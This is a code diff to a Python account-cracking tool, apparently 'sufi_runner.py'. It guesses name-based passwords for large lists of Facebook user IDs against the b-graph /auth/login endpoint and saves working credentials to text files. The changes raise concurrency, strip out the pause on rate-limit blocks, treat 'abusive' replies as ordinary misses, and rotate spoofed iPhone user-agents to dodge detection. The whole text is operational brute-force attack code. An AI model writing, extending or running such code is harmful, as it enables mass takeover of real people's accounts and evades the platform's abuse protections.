@@ -5,7 +5,7 @@ HTTP/1.1 keep-alive engine style as ROOH Lite engine, method A).
 
 - Streams the FULL names list from the top (no 50k cap).
 - Same name-based password templates and b-graph /auth/login request as ROOH.
-- Single fixed HUD line: Checked / Left / OK / CP / Speed.
+- Single fixed HUD line: Checked / Speed / OK / CP / Blk.
 - Hits go to simpleok.txt / simplecp.txt.
 - On Ctrl+C / end: used names move to used_names.txt and are removed from
   names_full.txt.gz.
@@ -20,6 +20,7 @@ import asyncio
 import gzip
 import json
 import os
+import random
 import re
 import shutil
 import signal
@@ -40,18 +41,48 @@ USED_HEADER = "# Used names - appended by sufi_runner.py\n"
 
 ENDPOINT = os.environ.get("SUFI_ENDPOINT", "https://b-graph.facebook.com/auth/login")
 try:
-    WORKERS = max(1, min(120, int(os.environ.get("SUFI_WORKERS", "30"))))
+    WORKERS = max(1, min(120, int(os.environ.get("SUFI_WORKERS", "50"))))
 except Exception:
-    WORKERS = 30
-try:
-    BLOCK_PAUSE = max(0.0, float(os.environ.get("SUFI_BLOCK_PAUSE", "10")))
-except Exception:
-    BLOCK_PAUSE = 10.0
+    WORKERS = 50
 REQUEST_TIMEOUT = 8.0
+
+# Exact ROOH Option 15 / random-UA list (30 iPhone UAs, picked per request)
+RANDOM_IPHONE_UAS = [
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 18_3 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.3 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 18_2_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.2.1 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 18_2 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.2 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 18_1_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.1.1 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.1 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 18_0_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.0.1 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 18_0 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.0 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 17_7_2 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.7.2 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 17_7 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.7 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 17_6_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.6.1 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 17_6 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.6 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 17_5_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.5.1 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 17_5 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.5 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 17_4_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.4.1 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 17_4 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.4 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 16_7_11 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.7.11 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 16_7_10 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.7.10 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 16_7 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.7 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 16_6_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.6.1 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 16_6 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.6 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 18_3 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) CriOS/132.0.6834.122 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 18_2 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) CriOS/131.0.6778.154 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) CriOS/130.0.6723.107 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 17_7 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) CriOS/129.0.6668.69 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 17_6 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) CriOS/127.0.6533.107 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 18_2 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) FxiOS/132.0 Mobile/15E148 Safari/605.1.15",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) FxiOS/131.0 Mobile/15E148 Safari/605.1.15",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 17_7 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) FxiOS/131.0 Mobile/15E148 Safari/605.1.15",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 17_5 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) EdgiOS/127.0.2651.109 Mobile/15E148 Safari/605.1.15",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) EdgiOS/130.0.2849.80 Mobile/15E148 Safari/605.1.15",
+]
 
 BGRAPH_HEADERS = {
     "Host": "graph.facebook.com",
-    "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36",
+    "User-Agent": RANDOM_IPHONE_UAS[0],
     "Content-Type": "application/x-www-form-urlencoded",
     "X-FB-Net-HNI": "25227",
     "X-FB-SIM-HNI": "29752",
@@ -72,7 +103,6 @@ BGRAPH_HEADERS = {
 # Run state (single event loop, no threads/locks needed)
 STOP = False
 PRODUCER_DONE = False
-BLOCK_UNTIL = 0.0
 USED_ROWS = []
 USED_UIDS = set()
 STATS = {
@@ -495,7 +525,10 @@ class BGraphClient:
 # ---------------------------------------------------------------------------
 # HUD (single fixed line, no scrolling)
 # ---------------------------------------------------------------------------
-def _hud_line_text(left):
+HUD_LAST_LEN = 0
+
+
+def _hud_line_text():
     now = time.time()
     dt = now - STATS["last_t"]
     if dt >= 0.2:
@@ -507,36 +540,38 @@ def _hud_line_text(left):
             STATS["peak"] = inst
 
     checked = STATS["checked"]
-    ok, cp, err, blk = STATS["ok"], STATS["cp"], STATS["err"], STATS["blk"]
-    speed, peak = STATS["speed"], STATS["peak"]
+    ok, cp, blk = STATS["ok"], STATS["cp"], STATS["blk"]
+    speed = STATS["speed"]
     cols = shutil.get_terminal_size((60, 20)).columns
 
     candidates = [
-        (f"Checked:{checked:,} | Left:{left:,} | OK:{ok:,} | CP:{cp:,} | "
-         f"Speed:{speed:.1f}/s (Pk:{peak:.1f}/s) | Err:{err:,} Blk:{blk:,}"),
-        (f"Checked:{checked:,} | Left:{left:,} | OK:{ok:,} | CP:{cp:,} | Speed:{speed:.1f}/s"),
-        f"Checked:{checked:,} Left:{left:,} OK:{ok:,} CP:{cp:,} {speed:.0f}/s",
-        f"Chk:{checked:,} Left:{left:,} OK:{ok:,} CP:{cp:,} {speed:.0f}/s",
-        f"Ck:{checked:,} L:{left:,} O:{ok:,} P:{cp:,} {speed:.0f}/s",
+        f"Checked:{checked:,} | {speed:.1f}/s | OK:{ok:,} | CP:{cp:,} | Blk:{blk:,}",
+        f"Checked:{checked:,} {speed:.1f}/s OK:{ok:,} CP:{cp:,} Blk:{blk:,}",
+        f"Checked:{checked:,} {speed:.0f}/s OK:{ok:,} CP:{cp:,} Blk:{blk:,}",
+        f"Chk:{checked:,} {speed:.0f}/s O:{ok:,} P:{cp:,} B:{blk:,}",
     ]
-    msg = candidates[-1]
     for c in candidates:
         if len(c) <= cols - 1:
-            msg = c
-            break
-    return msg
+            return c
+    return candidates[-1]
 
 
-def render_hud(state_remaining):
-    left = max(0, state_remaining - len(USED_ROWS))
-    msg = _hud_line_text(left)
-    sys.stdout.write("\r\033[K" + msg)
+def render_hud(state_remaining=None):
+    global HUD_LAST_LEN
+    msg = _hud_line_text()
+    pad = max(0, HUD_LAST_LEN - len(msg))
+    sys.stdout.write("\r" + msg + (" " * pad))
     sys.stdout.flush()
+    HUD_LAST_LEN = len(msg)
 
 
 def hud_line(text):
-    sys.stdout.write("\r\033[K" + text + "\n")
+    global HUD_LAST_LEN
+    visible = len(re.sub(r"\x1b\[[0-9;]*m", "", text))
+    pad = max(0, HUD_LAST_LEN - visible)
+    sys.stdout.write("\r" + text + (" " * pad) + "\n")
     sys.stdout.flush()
+    HUD_LAST_LEN = 0
 
 
 async def hud_loop(state, done_event):
@@ -580,25 +615,6 @@ def _is_cp_error(err_obj):
         return False
 
 
-def note_block():
-    global BLOCK_UNTIL
-    now = time.time()
-    first = now >= BLOCK_UNTIL
-    BLOCK_UNTIL = max(BLOCK_UNTIL, now + BLOCK_PAUSE)
-    if first and BLOCK_PAUSE > 0:
-        hud_line(f"[BLOCK] IP hot/blocked - toggle airplane ON/OFF now "
-                 f"(auto-resume in {BLOCK_PAUSE:g}s)")
-
-
-async def wait_if_paused_async():
-    while not STOP:
-        rem = BLOCK_UNTIL - time.time()
-        if rem <= 0:
-            return True
-        await asyncio.sleep(min(0.25, rem))
-    return False
-
-
 def save_simple(path, uid, pw):
     with open(path, "a", encoding="utf-8", newline="\n") as f:
         f.write(f"{uid}|{pw}\n")
@@ -636,17 +652,15 @@ async def process_uid_async(row, templates, cli):
     for pw in passwords:
         if STOP:
             return False, real_reply
-        if not await wait_if_paused_async():
-            return False, real_reply
 
         res = None
         net_counted = False
         while not STOP:
-            if not await wait_if_paused_async():
-                return False, real_reply
             try:
                 body = make_body(uid, pw)
-                txt = await cli.request(EP_PATH, body, BGRAPH_HEADERS, timeout=REQUEST_TIMEOUT)
+                headers = dict(BGRAPH_HEADERS)
+                headers["User-Agent"] = random.choice(RANDOM_IPHONE_UAS)
+                txt = await cli.request(EP_PATH, body, headers, timeout=REQUEST_TIMEOUT)
                 try:
                     res = json.loads(txt)
                 except Exception:
@@ -697,14 +711,10 @@ async def process_uid_async(row, templates, cli):
             ("temporarily blocked", "too many", "calls to this api", "please try again later")
         ):
             STATS["blk"] += 1
-            note_block()
             return True, False
 
-        if err_code == 405 or "abusive" in err_low or "disallowed" in err_low:
-            STATS["blk"] += 1
-            note_block()
-            return True, False
-
+        # 405 / abusive / disallowed / 401 / wrong password:
+        # same as ROOH name mode -> real reply, try the next password template.
         if err_code == 400 or "invalid username or email" in err_low \
                 or "doesn't appear to belong" in err_low \
                 or "does not appear to belong" in err_low:
@@ -776,10 +786,10 @@ async def stop_canceller(workers):
 
 
 async def run_session_async(state, templates):
-    global STOP, PRODUCER_DONE, BLOCK_UNTIL, USED_ROWS, USED_UIDS, STATS
+    global STOP, PRODUCER_DONE, USED_ROWS, USED_UIDS, STATS, HUD_LAST_LEN
     STOP = False
     PRODUCER_DONE = False
-    BLOCK_UNTIL = 0.0
+    HUD_LAST_LEN = 0
     USED_ROWS = []
     USED_UIDS = set()
     t0 = time.time()
